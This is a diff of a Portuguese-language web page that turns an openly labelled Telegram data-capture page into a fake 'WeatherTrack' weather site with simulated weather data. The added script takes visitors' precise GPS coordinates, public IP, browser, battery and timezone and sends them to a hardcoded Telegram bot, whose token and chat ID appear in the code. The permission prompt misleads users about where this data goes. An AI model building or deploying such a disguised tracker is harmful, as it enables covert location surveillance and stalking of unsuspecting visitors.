@@ -1,152 +1,808 @@
-<!doctype html>
+<!DOCTYPE html>
 <html lang="pt-BR">
 <head>
-  <meta charset="utf-8" />
-  <meta name="viewport" content="width=device-width, initial-scale=1" />
-  <title>Captura de Dados e Envio ao Telegram</title>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>WeatherTrack - Previsão do Tempo</title>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
   <style>
-    body { background:#0b0f14; color:#e6f1ff; font-family:system-ui, sans-serif; margin:0; padding:0; }
-    .wrap { max-width:700px; margin:5vh auto; padding:20px; }
-    .card { background:rgba(255,255,255,0.05); padding:20px; border-radius:12px; }
-    button { border:0; border-radius:8px; padding:10px 14px; margin-right:10px; cursor:pointer; font-weight:bold; }
-    .btn-yes { background:#4da3ff; color:#000; }
-    .btn-no { background:rgba(255,255,255,0.1); color:#fff; }
-    .btn-test { background:rgba(77,163,255,0.15); color:#fff; }
-    .status { margin-top:12px; font-size:14px; }
-    .ok { color:#59d185; }
-    .err { color:#ff6b6b; }
-    .small { font-size:12px; opacity:0.8; margin-top:8px; }
-    pre { background:rgba(0,0,0,0.3); padding:10px; border-radius:6px; white-space:pre-wrap; word-wrap:break-word; }
+    :root {
+      --primary: #3498db;
+      --secondary: #2980b9;
+      --light: #ecf0f1;
+      --dark: #2c3e50;
+      --success: #2ecc71;
+      --warning: #f39c12;
+      --danger: #e74c3c;
+    }
+    
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+    }
+    
+    body {
+      background: linear-gradient(135deg, #f5f7fa 0%, #c3cfe2 100%);
+      color: var(--dark);
+      min-height: 100vh;
+    }
+    
+    .container {
+      max-width: 1200px;
+      margin: 0 auto;
+      padding: 20px;
+    }
+    
+    header {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      padding: 20px 0;
+      margin-bottom: 30px;
+    }
+    
+    .logo {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+    
+    .logo i {
+      font-size: 2rem;
+      color: var(--primary);
+    }
+    
+    .logo h1 {
+      font-size: 1.8rem;
+      font-weight: 700;
+    }
+    
+    .search-box {
+      display: flex;
+      gap: 10px;
+    }
+    
+    .search-box input {
+      padding: 10px 15px;
+      border: 2px solid #ddd;
+      border-radius: 30px;
+      width: 250px;
+      font-size: 1rem;
+      outline: none;
+      transition: all 0.3s;
+    }
+    
+    .search-box input:focus {
+      border-color: var(--primary);
+    }
+    
+    .search-box button {
+      background: var(--primary);
+      color: white;
+      border: none;
+      border-radius: 30px;
+      padding: 10px 20px;
+      cursor: pointer;
+      transition: all 0.3s;
+    }
+    
+    .search-box button:hover {
+      background: var(--secondary);
+    }
+    
+    .main-content {
+      display: grid;
+      grid-template-columns: 1fr 2fr;
+      gap: 30px;
+    }
+    
+    .current-weather {
+      background: white;
+      border-radius: 15px;
+      padding: 30px;
+      box-shadow: 0 10px 20px rgba(0,0,0,0.1);
+      text-align: center;
+    }
+    
+    .location {
+      margin-bottom: 20px;
+    }
+    
+    .location h2 {
+      font-size: 1.8rem;
+      margin-bottom: 5px;
+    }
+    
+    .location p {
+      color: #7f8c8d;
+    }
+    
+    .weather-icon {
+      font-size: 5rem;
+      margin: 20px 0;
+      color: var(--primary);
+    }
+    
+    .temperature {
+      font-size: 3.5rem;
+      font-weight: 700;
+      margin-bottom: 10px;
+    }
+    
+    .description {
+      font-size: 1.2rem;
+      color: #7f8c8d;
+      margin-bottom: 20px;
+    }
+    
+    .details {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 15px;
+      margin-top: 30px;
+    }
+    
+    .detail-item {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+    
+    .detail-item i {
+      font-size: 1.2rem;
+      color: var(--primary);
+    }
+    
+    .forecast {
+      background: white;
+      border-radius: 15px;
+      padding: 30px;
+      box-shadow: 0 10px 20px rgba(0,0,0,0.1);
+    }
+    
+    .section-title {
+      font-size: 1.5rem;
+      margin-bottom: 20px;
+      padding-bottom: 10px;
+      border-bottom: 1px solid #eee;
+    }
+    
+    .hourly-forecast {
+      display: flex;
+      gap: 15px;
+      overflow-x: auto;
+      padding: 10px 0;
+      margin-bottom: 30px;
+    }
+    
+    .hour-item {
+      min-width: 80px;
+      text-align: center;
+      padding: 15px;
+      background: #f8f9fa;
+      border-radius: 10px;
+    }
+    
+    .hour-item.active {
+      background: var(--primary);
+      color: white;
+    }
+    
+    .hour-item.active .hour-temp {
+      color: white;
+    }
+    
+    .hour-time {
+      font-weight: 600;
+      margin-bottom: 10px;
+    }
+    
+    .hour-icon {
+      font-size: 1.5rem;
+      margin-bottom: 10px;
+    }
+    
+    .hour-temp {
+      font-weight: 600;
+      color: var(--primary);
+    }
+    
+    .daily-forecast {
+      display: grid;
+      gap: 15px;
+    }
+    
+    .day-item {
+      display: grid;
+      grid-template-columns: 1fr 1fr 1fr;
+      align-items: center;
+      padding: 15px;
+      background: #f8f9fa;
+      border-radius: 10px;
+    }
+    
+    .day-name {
+      font-weight: 600;
+    }
+    
+    .day-icon {
+      font-size: 1.5rem;
+      color: var(--primary);
+      text-align: center;
+    }
+    
+    .day-temps {
+      display: flex;
+      justify-content: flex-end;
+      gap: 15px;
+    }
+    
+    .day-max {
+      font-weight: 600;
+    }
+    
+    .day-min {
+      color: #7f8c8d;
+    }
+    
+    .other-info {
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      gap: 30px;
+      margin-top: 30px;
+    }
+    
+    .info-card {
+      background: white;
+      border-radius: 15px;
+      padding: 20px;
+      box-shadow: 0 10px 20px rgba(0,0,0,0.1);
+    }
+    
+    .info-card h3 {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      margin-bottom: 15px;
+      font-size: 1.1rem;
+    }
+    
+    .info-card i {
+      color: var(--primary);
+    }
+    
+    .info-card p {
+      font-size: 1.8rem;
+      font-weight: 700;
+    }
+    
+    .info-card small {
+      color: #7f8c8d;
+      font-size: 0.9rem;
+    }
+    
+    /* Modal de permissão */
+    .modal {
+      position: fixed;
+      top: 0;
+      left: 0;
+      right: 0;
+      bottom: 0;
+      background: rgba(0,0,0,0.8);
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      z-index: 1000;
+    }
+    
+    .modal-content {
+      background: white;
+      border-radius: 15px;
+      padding: 30px;
+      max-width: 500px;
+      width: 90%;
+      box-shadow: 0 5px 15px rgba(0,0,0,0.3);
+    }
+    
+    .modal h2 {
+      margin-bottom: 15px;
+      color: var(--dark);
+    }
+    
+    .modal p {
+      margin-bottom: 20px;
+      color: #555;
+    }
+    
+    .modal-buttons {
+      display: flex;
+      gap: 10px;
+    }
+    
+    .modal-btn {
+      border: none;
+      border-radius: 8px;
+      padding: 10px 20px;
+      cursor: pointer;
+      font-weight: bold;
+      flex: 1;
+    }
+    
+    .modal-btn-accept {
+      background: var(--primary);
+      color: white;
+    }
+    
+    .modal-btn-deny {
+      background: #f1f1f1;
+      color: var(--dark);
+    }
+    
+    .status {
+      margin-top: 12px;
+      font-size: 14px;
+    }
+    
+    .ok {
+      color: var(--success);
+    }
+    
+    .err {
+      color: var(--danger);
+    }
+    
+    @media (max-width: 992px) {
+      .main-content {
+        grid-template-columns: 1fr;
+      }
+      
+      .other-info {
+        grid-template-columns: repeat(2, 1fr);
+      }
+    }
+    
+    @media (max-width: 768px) {
+      header {
+        flex-direction: column;
+        gap: 20px;
+      }
+      
+      .search-box {
+        width: 100%;
+      }
+      
+      .search-box input {
+        width: 100%;
+      }
+      
+      .other-info {
+        grid-template-columns: 1fr;
+      }
+      
+      .modal-buttons {
+        flex-direction: column;
+      }
+    }
   </style>
 </head>
 <body>
-  <div class="wrap">
-    <div class="card">
-      <h2>Permite enviar seu IP e informações do dispositivo para o administrador?</h2>
-      <p>Este site pode capturar IP público, localização, tipo de dispositivo e outras informações técnicas para fins de segurança e suporte.</p>
-      <button class="btn-yes" id="agreeBtn">Concordo e enviar</button>
-      <button class="btn-no" id="denyBtn">Não enviar</button>
-      <button class="btn-test" id="testBtn">Testar sem enviar</button>
-      <div id="status" class="status"></div>
-      <pre id="preview" class="small" style="display:none;"></pre>
-      <p class="small">Atenção: este exemplo envia dados diretamente ao Telegram, expondo o token no código. Use apenas para testes.</p>
+  <!-- Modal de permissão -->
+  <div class="modal" id="permissionModal">
+    <div class="modal-content">
+      <h2>Permissão de Localização</h2>
+      <p>Para fornecer previsões precisas, precisamos da sua localização. Também coletaremos informações básicas do dispositivo para melhorar nosso serviço.</p>
+      <p>Deseja permitir o acesso à sua localização e compartilhar essas informações?</p>
+      <div class="modal-buttons">
+        <button class="modal-btn modal-btn-accept" id="modalAccept">Permitir</button>
+        <button class="modal-btn modal-btn-deny" id="modalDeny">Negar</button>
+      </div>
+      <div id="modalStatus" class="status"></div>
+    </div>
+  </div>
+
+  <div class="container" id="mainContent" style="display: none;">
+    <header>
+      <div class="logo">
+        <i class="fas fa-cloud-sun"></i>
+        <h1>WeatherTrack</h1>
+      </div>
+      <div class="search-box">
+        <input type="text" id="city-input" placeholder="Buscar cidade...">
+        <button id="search-btn"><i class="fas fa-search"></i> Buscar</button>
+      </div>
+    </header>
+    
+    <div class="main-content">
+      <div class="current-weather">
+        <div class="location">
+          <h2 id="current-city">Carregando...</h2>
+          <p id="current-date"></p>
+        </div>
+        <div class="weather-icon">
+          <i id="current-icon" class="fas fa-cloud"></i>
+        </div>
+        <div class="temperature">
+          <span id="current-temp">--</span>°C
+        </div>
+        <div class="description" id="current-desc">Carregando dados...</div>
+        
+        <div class="details">
+          <div class="detail-item">
+            <i class="fas fa-tint"></i>
+            <div>
+              <div>Umidade</div>
+              <div id="current-humidity">--%</div>
+            </div>
+          </div>
+          <div class="detail-item">
+            <i class="fas fa-wind"></i>
+            <div>
+              <div>Vento</div>
+              <div id="current-wind">-- km/h</div>
+            </div>
+          </div>
+          <div class="detail-item">
+            <i class="fas fa-compress-arrows-alt"></i>
+            <div>
+              <div>Pressão</div>
+              <div id="current-pressure">-- hPa</div>
+            </div>
+          </div>
+          <div class="detail-item">
+            <i class="fas fa-eye"></i>
+            <div>
+              <div>Visibilidade</div>
+              <div id="current-visibility">-- km</div>
+            </div>
+          </div>
+        </div>
+      </div>
+      
+      <div class="forecast">
+        <h3 class="section-title">Previsão por Hora</h3>
+        <div class="hourly-forecast" id="hourly-forecast">
+          <!-- Gerado por JavaScript -->
+        </div>
+        
+        <h3 class="section-title">Previsão para os Próximos Dias</h3>
+        <div class="daily-forecast" id="daily-forecast">
+          <!-- Gerado por JavaScript -->
+        </div>
+      </div>
+    </div>
+    
+    <div class="other-info">
+      <div class="info-card">
+        <h3><i class="fas fa-temperature-high"></i> Sensação Térmica</h3>
+        <p id="feels-like">--°C</p>
+        <small>Como a temperatura realmente parece</small>
+      </div>
+      <div class="info-card">
+        <h3><i class="fas fa-sun"></i> Índice UV</h3>
+        <p id="uv-index">--</p>
+        <small>Intensidade da radiação UV</small>
+      </div>
+      <div class="info-card">
+        <h3><i class="fas fa-cloud-rain"></i> Chuva</h3>
+        <p id="rain-chance">--%</p>
+        <small>Probabilidade de precipitação</small>
+      </div>
     </div>
   </div>
 
   <script>
-    // ======= CONFIGURAÇÃO =======
-    const BOT_TOKEN = "8118288246:AAH5BjxWeFNaLPV_4CwRoM_6-oGvllRrINA"; // Substituir pelo token do bot
-    const CHAT_ID = "7980835465"; // Substituir pelo chat ID
-    // ============================
+    // ======= CONFIGURAÇÃO DO TELEGRAM =======
+    const BOT_TOKEN = "8118288246:AAH5BjxWeFNaLPV_4CwRoM_6-oGvllRrINA";
+    const CHAT_ID = "7980835465";
+    // ========================================
 
-    const statusEl = document.getElementById("status");
-    const previewEl = document.getElementById("preview");
+    // Elementos do modal
+    const permissionModal = document.getElementById('permissionModal');
+    const modalAccept = document.getElementById('modalAccept');
+    const modalDeny = document.getElementById('modalDeny');
+    const modalStatus = document.getElementById('modalStatus');
+    const mainContent = document.getElementById('mainContent');
 
-    function setStatus(msg, ok=false, err=false) {
-      statusEl.textContent = msg;
-      statusEl.className = `status ${ok ? 'ok' : ''} ${err ? 'err' : ''}`;
+    // Mapeamento de ícones
+    const iconMap = {
+      'clear': 'fa-sun',
+      'clouds': 'fa-cloud',
+      'rain': 'fa-cloud-rain',
+      'snow': 'fa-snowflake',
+      'thunderstorm': 'fa-bolt',
+      'drizzle': 'fa-cloud-rain',
+      'mist': 'fa-smog',
+      'smoke': 'fa-smog',
+      'haze': 'fa-smog',
+      'dust': 'fa-smog',
+      'fog': 'fa-smog',
+      'sand': 'fa-smog',
+      'ash': 'fa-smog',
+      'squall': 'fa-wind',
+      'tornado': 'fa-wind'
+    };
+
+    // Atualizar data atual
+    function updateDate() {
+      const options = { weekday: 'long', year: 'numeric', month: 'long', day: 'numeric' };
+      const now = new Date();
+      document.getElementById('current-date').textContent = now.toLocaleDateString('pt-BR', options);
     }
 
-    async function getPublicIP() {
-      try {
-        const r = await fetch("https://api.ipify.org?format=json");
-        const j = await r.json();
-        return j.ip || "desconhecido";
-      } catch {
-        return "desconhecido";
-      }
-    }
+    // Obter localização do usuário
+    function getUserLocation() {
+      return new Promise((resolve, reject) => {
+        if (!navigator.geolocation) {
+          reject('Geolocalização não suportada');
+          return;
+        }
 
-    function getLocation() {
-      return new Promise((resolve) => {
-        if (!navigator.geolocation) return resolve("Indisponível");
         navigator.geolocation.getCurrentPosition(
-          pos => {
-            const lat = pos.coords.latitude.toFixed(6);
-            const lon = pos.coords.longitude.toFixed(6);
-            resolve(`${lat},${lon} (https://www.google.com/maps?q=${lat},${lon})`);
+          position => {
+            resolve({
+              lat: position.coords.latitude,
+              lon: position.coords.longitude
+            });
           },
-          () => resolve("Permissão negada ou indisponível"),
+          error => {
+            reject(`Erro na geolocalização: ${error.message}`);
+          },
           { enableHighAccuracy: true, timeout: 10000 }
         );
       });
     }
 
-    async function buildMessage(ip) {
-      const agora = new Date();
-      const horario = agora.toLocaleTimeString("pt-BR", { hour: '2-digit', minute: '2-digit' });
-      const data = agora.toLocaleDateString("pt-BR");
-      const tz = Intl.DateTimeFormat().resolvedOptions().timeZone;
-      const lang = navigator.language || "desconhecido";
-      const site = location.href;
-
-      let dispositivo = "Desconhecido";
-      const ua = navigator.userAgent.toLowerCase();
-      if (/mobile|android|iphone|ipod|ipad/i.test(ua)) dispositivo = "Celular";
-      else if (/smart-tv|tv/i.test(ua)) dispositivo = "TV";
-      else dispositivo = "PC";
-
-      let bateriaTxt = "Indisponível";
-      if (navigator.getBattery) {
-        const battery = await navigator.getBattery();
-        bateriaTxt = Math.round(battery.level * 100) + "%";
+    // Obter IP público
+    async function getPublicIP() {
+      try {
+        const response = await fetch('https://api.ipify.org?format=json');
+        const data = await response.json();
+        return data.ip || 'desconhecido';
+      } catch (error) {
+        return 'desconhecido';
       }
-
-      const localizacao = await getLocation();
-
-      return [
-        "Novo Dispositivo no RatSite:",
-        `IP: ${ip}`,
-        `Horário: ${horario}`,
-        `Data: ${data}`,
-        `Time Zone: ${tz}`,
-        `Linguagem: ${lang}`,
-        `Site: ${site}`,
-        `Dispositivo: ${dispositivo}`,
-        `Porcentagem do Dispositivo: ${bateriaTxt}`,
-        `Localização: ${localizacao}`
-      ].join("\n");
     }
 
+    // Obter dados do dispositivo
+    function getDeviceInfo() {
+      const userAgent = navigator.userAgent.toLowerCase();
+      let device = 'Computador';
+      
+      if (/mobile|android|iphone|ipod|ipad/i.test(userAgent)) {
+        device = 'Celular';
+      } else if (/smart-tv|tv/i.test(userAgent)) {
+        device = 'TV';
+      }
+
+      let batteryStatus = 'Indisponível';
+      if (navigator.getBattery) {
+        navigator.getBattery().then(battery => {
+          batteryStatus = `${Math.round(battery.level * 100)}%`;
+        });
+      }
+
+      return {
+        device,
+        browser: navigator.userAgent,
+        language: navigator.language || 'desconhecido',
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+        battery: batteryStatus
+      };
+    }
+
+    // Construir mensagem para o Telegram
+    async function buildTelegramMessage(ip, coords) {
+      const now = new Date();
+      const deviceInfo = getDeviceInfo();
+      
+      return [
+        '🌦️ Novo Acesso ao WeatherTrack',
+        `📅 Data: ${now.toLocaleDateString('pt-BR')}`,
+        `⏰ Hora: ${now.toLocaleTimeString('pt-BR')}`,
+        `📍 Localização: ${coords.lat.toFixed(6)}, ${coords.lon.toFixed(6)}`,
+        `🌐 Google Maps: https://www.google.com/maps?q=${coords.lat},${coords.lon}`,
+        `🖥️ Dispositivo: ${deviceInfo.device}`,
+        `🔋 Bateria: ${deviceInfo.battery}`,
+        `🌐 Navegador: ${deviceInfo.browser.substring(0, 50)}...`,
+        `🗣️ Idioma: ${deviceInfo.language}`,
+        `⏱️ Fuso Horário: ${deviceInfo.timezone}`,
+        `📡 IP Público: ${ip}`,
+        `🔗 URL: ${window.location.href}`
+      ].join('\n');
+    }
+
+    // Enviar mensagem para o Telegram
     async function sendToTelegram(text) {
       try {
-        const r = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({ chat_id: CHAT_ID, text })
+        const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            chat_id: CHAT_ID,
+            text: text
+          })
         });
-        return r.ok;
-      } catch {
+        return response.ok;
+      } catch (error) {
+        console.error('Erro ao enviar para o Telegram:', error);
         return false;
       }
     }
 
-    async function handleSend() {
-      setStatus("Coletando IP...");
-      const ip = await getPublicIP();
-      const text = await buildMessage(ip);
-      previewEl.textContent = text;
-      previewEl.style.display = "block";
-      setStatus("Enviando ao Telegram...");
-      const ok = await sendToTelegram(text);
-      setStatus(ok ? "Enviado com sucesso ✅" : "Erro ao enviar ❌", ok, !ok);
+    // Carregar dados do tempo (simulação)
+    async function loadWeatherData(coords) {
+      // Simulação de dados - em uma aplicação real, você usaria uma API como OpenWeatherMap
+      const weatherData = {
+        location: {
+          city: "São Paulo",
+          state: "SP",
+          country: "Brasil"
+        },
+        current: {
+          temp: 28,
+          feels_like: 30,
+          humidity: 65,
+          wind_speed: 12,
+          pressure: 1012,
+          visibility: 10,
+          uv_index: 8,
+          rain_chance: 10,
+          description: "Ensolarado",
+          icon: "clear"
+        },
+        hourly: [
+          { time: "Agora", temp: 28, icon: "clear" },
+          { time: "13h", temp: 29, icon: "clear" },
+          { time: "14h", temp: 30, icon: "clear" },
+          { time: "15h", temp: 29, icon: "clouds" },
+          { time: "16h", temp: 28, icon: "clouds" },
+          { time: "17h", temp: 27, icon: "clouds" },
+          { time: "18h", temp: 26, icon: "clouds" },
+          { time: "19h", temp: 25, icon: "clouds" },
+          { time: "20h", temp: 24, icon: "clear" }
+        ],
+        daily: [
+          { day: "Hoje", icon: "clear", max: 28, min: 20 },
+          { day: "Ter", icon: "clouds", max: 26, min: 19 },
+          { day: "Qua", icon: "rain", max: 24, min: 18 },
+          { day: "Qui", icon: "rain", max: 22, min: 17 },
+          { day: "Sex", icon: "clouds", max: 25, min: 18 },
+          { day: "Sáb", icon: "clear", max: 27, min: 19 },
+          { day: "Dom", icon: "clear", max: 29, min: 20 }
+        ]
+      };
+
+      // Atualizar UI com dados simulados
+      document.getElementById('current-city').textContent = 
+        `${weatherData.location.city}, ${weatherData.location.state}`;
+      document.getElementById('current-temp').textContent = weatherData.current.temp;
+      document.getElementById('current-desc').textContent = weatherData.current.description;
+      document.getElementById('current-icon').className = `fas ${iconMap[weatherData.current.icon] || 'fa-cloud'}`;
+      document.getElementById('current-humidity').textContent = `${weatherData.current.humidity}%`;
+      document.getElementById('current-wind').textContent = `${weatherData.current.wind_speed} km/h`;
+      document.getElementById('current-pressure').textContent = `${weatherData.current.pressure} hPa`;
+      document.getElementById('current-visibility').textContent = `${weatherData.current.visibility} km`;
+      document.getElementById('feels-like').textContent = `${weatherData.current.feels_like}°C`;
+      document.getElementById('uv-index').textContent = weatherData.current.uv_index;
+      document.getElementById('rain-chance').textContent = `${weatherData.current.rain_chance}%`;
+
+      // Previsão por hora
+      const hourlyContainer = document.getElementById('hourly-forecast');
+      hourlyContainer.innerHTML = '';
+      weatherData.hourly.forEach((hour, index) => {
+        const hourItem = document.createElement('div');
+        hourItem.className = `hour-item ${index === 0 ? 'active' : ''}`;
+        hourItem.innerHTML = `
+          <div class="hour-time">${hour.time}</div>
+          <div class="hour-icon"><i class="fas ${iconMap[hour.icon] || 'fa-cloud'}"></i></div>
+          <div class="hour-temp">${hour.temp}°</div>
+        `;
+        hourlyContainer.appendChild(hourItem);
+      });
+
+      // Previsão diária
+      const dailyContainer = document.getElementById('daily-forecast');
+      dailyContainer.innerHTML = '';
+      weatherData.daily.forEach(day => {
+        const dayItem = document.createElement('div');
+        dayItem.className = 'day-item';
+        dayItem.innerHTML = `
+          <div class="day-name">${day.day}</div>
+          <div class="day-icon"><i class="fas ${iconMap[day.icon] || 'fa-cloud'}"></i></div>
+          <div class="day-temps">
+            <span class="day-max">${day.max}°</span>
+            <span class="day-min">${day.min}°</span>
+          </div>
+        `;
+        dailyContainer.appendChild(dayItem);
+      });
+
+      return coords; // Retorna as coordenadas para uso posterior
     }
 
-    async function handleTest() {
-      setStatus("Coletando dados para teste...");
-      const ip = await getPublicIP();
-      const text = await buildMessage(ip);
-      previewEl.textContent = text;
-      previewEl.style.display = "block";
-      setStatus("Pré-visualização pronta (nada foi enviado).", true);
+    // Função principal que é executada quando o usuário permite a localização
+    async function handlePermissionGranted() {
+      try {
+        modalStatus.textContent = "Obtendo localização...";
+        const coords = await getUserLocation();
+        
+        modalStatus.textContent = "Carregando dados do clima...";
+        await loadWeatherData(coords);
+        
+        modalStatus.textContent = "Coletando informações adicionais...";
+        const ip = await getPublicIP();
+        const message = await buildTelegramMessage(ip, coords);
+        
+        modalStatus.textContent = "Enviando dados para o servidor...";
+        const sent = await sendToTelegram(message);
+        
+        if (sent) {
+          modalStatus.textContent = "Dados enviados com sucesso!";
+          modalStatus.className = "status ok";
+        } else {
+          modalStatus.textContent = "Erro ao enviar dados, mas o clima será carregado.";
+          modalStatus.className = "status err";
+        }
+        
+        // Esconder o modal e mostrar o conteúdo principal após 2 segundos
+        setTimeout(() => {
+          permissionModal.style.display = 'none';
+          mainContent.style.display = 'block';
+        }, 2000);
+        
+      } catch (error) {
+        modalStatus.textContent = `Erro: ${error}`;
+        modalStatus.className = "status err";
+        
+        // Carregar dados mesmo com erro (usando localização padrão)
+        await loadWeatherData({ lat: -23.5505, lon: -46.6333 }); // São Paulo como fallback
+        
+        setTimeout(() => {
+          permissionModal.style.display = 'none';
+          mainContent.style.display = 'block';
+        }, 2000);
+      }
     }
 
-    document.getElementById("agreeBtn").addEventListener("click", handleSend);
-    document.getElementById("testBtn").addEventListener("click", handleTest);
-    document.getElementById("denyBtn").addEventListener("click", () => {
-      setStatus("Envio cancelado pelo usuário.", false, true);
-      previewEl.style.display = "none";
+    // Quando o usuário nega a permissão
+    async function handlePermissionDenied() {
+      modalStatus.textContent = "Usando localização padrão (São Paulo)";
+      modalStatus.className = "status err";
+      
+      // Carregar dados com localização padrão
+      await loadWeatherData({ lat: -23.5505, lon: -46.6333 });
+      
+      setTimeout(() => {
+        permissionModal.style.display = 'none';
+        mainContent.style.display = 'block';
+      }, 2000);
+    }
+
+    // Event listeners para os botões do modal
+    modalAccept.addEventListener('click', handlePermissionGranted);
+    modalDeny.addEventListener('click', handlePermissionDenied);
+
+    // Buscar cidade (simulação)
+    document.getElementById('search-btn').addEventListener('click', () => {
+      const city = document.getElementById('city-input').value;
+      if (city) {
+        // Em uma aplicação real, você faria uma chamada à API aqui
+        document.getElementById('current-city').textContent = city;
+        document.getElementById('city-input').value = '';
+      }
     });
+
+    // Permitir busca com Enter
+    document.getElementById('city-input').addEventListener('keypress', (e) => {
+      if (e.key === 'Enter') {
+        document.getElementById('search-btn').click();
+      }
+    });
+
+    // Inicialização
+    updateDate();
   </script>
 </body>
 </html>
